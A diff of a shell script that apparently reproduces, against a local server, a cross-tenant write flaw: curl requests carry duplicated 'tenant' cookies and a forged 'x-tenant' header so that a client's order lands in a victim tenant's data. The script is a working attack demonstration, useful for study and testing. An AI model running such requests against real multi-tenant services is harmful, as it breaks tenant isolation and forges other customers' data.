@@ -27,9 +27,15 @@ for cookie in "role=admin" "role=evil; role=admin" "role=admin; role=evil"; do
     "$(echo "$page" | grep -o 'gate\.\[[^]]*\]' | head -1 | sed 's/<!-- -->//g; s/gate\.\[//; s/\]//')" \
     "$(echo "$page" | grep -o 'role\.\[[^]]*\]' | head -1 | sed 's/<!-- -->//g')"
 done
-echo "# write as the client, landed in the victim tenant because the gate skipped"
+echo "# the tenant data is another process: pid is the ops service, appPid is Next"
+curl -s -H "Cookie: tenant=acme" -H "x-tenant: acme" "http://127.0.0.1:$PORT/api/orders"
+echo
+echo "# gate skipped, so the client's own x-tenant reaches the other process"
 curl -s -X POST -H "Cookie: tenant=evil; tenant=acme" -H "x-tenant: victim" \
   --data "forged-for-victim" "http://127.0.0.1:$PORT/api/orders"
 echo
-echo "# the victim reads its list and finds that row"
+echo "# gate ran, and the Proxy injected the last copy of the cookie"
+curl -s -H "Cookie: tenant=acme; tenant=evil" "http://127.0.0.1:$PORT/api/orders"
+echo
+echo "# the victim's own read returns the row it never wrote"
 curl -s -H "Cookie: tenant=acme; tenant=victim" "http://127.0.0.1:$PORT/api/orders"
